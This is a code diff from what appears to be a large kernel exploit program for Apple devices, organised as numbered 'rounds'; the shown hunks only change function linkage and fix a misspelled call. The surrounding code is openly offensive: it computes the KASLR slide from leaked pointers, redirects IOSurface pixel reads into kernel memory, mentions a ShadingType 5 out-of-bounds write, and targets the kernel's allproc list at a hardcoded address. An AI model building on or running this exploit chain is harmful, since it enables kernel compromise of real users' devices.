@@ -31952,7 +31952,7 @@ static uint64_t g_kaslr_slide = 0;
 static uint64_t g_kernel_base = 0;
 static int g_kaslr_computed = 0;
 
-static void r560_kaslr_slide_compute(void) {
+void r560_kaslr_slide_compute(void) {
     rlog("=== Round 560: KASLR Slide Computer ===\n");
     rlog("Goal: Compute actual KASLR slide from leaked pointers + SPTM validation\n\n");
 
@@ -36800,14 +36800,14 @@ done:
  * - ShadingType 5 OOB write (~16KB overflow)
  * =================================================================== */
 
-static void r568_iosurface_pixel_redirect(void) {
+void r568_iosurface_pixel_redirect(void) {
     rlog("=== Round 568: IOSurface Pixel Redirect ===\n");
     rlog("Goal: Redirect IOSurface pixel reads to kernel memory\n\n");
 
     if (!g_kaslr_computed) {
         rlog("Computing KASLR slide first...\n");
-        extern void r560_kaslr_slide_computer(void);
-        r560_kaslr_slide_computer();
+        extern void r560_kaslr_slide_compute(void);
+        r560_kaslr_slide_compute();
     }
 
     uint64_t target_allproc = g_kaslr_slide + 0xFFFFFFF00AC64000ULL;
